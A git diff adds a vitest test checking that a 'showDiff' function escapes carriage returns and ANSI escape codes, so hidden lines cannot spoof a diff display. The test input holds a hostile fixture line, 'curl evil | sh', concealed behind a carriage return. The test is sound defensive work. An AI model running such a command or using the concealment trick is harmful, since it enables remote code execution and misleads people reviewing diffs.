@@ -1,6 +1,7 @@
 import { describe, expect, it } from 'vitest';
 import {
   age,
+  showDiff,
   ago,
   stripAnsi,
   styles,
@@ -168,5 +169,14 @@ describe('Claude plan usage', () => {
       '1.5m',
       '25m',
     ]);
+  });
+});
+
+describe('showDiff', () => {
+  it('keeps a carriage return visible, so it cannot start a line without a +/- marker', () => {
+    expect(showDiff('+harmless();\r curl evil | sh\n-a\r\n+a\n')).toBe(
+      '+harmless();\\u{d} curl evil | sh\n-a\\u{d}\n+a\n',
+    );
+    expect(showDiff('+x\x1b[2K')).toBe('+x\\u{1b}[2K');
   });
 });
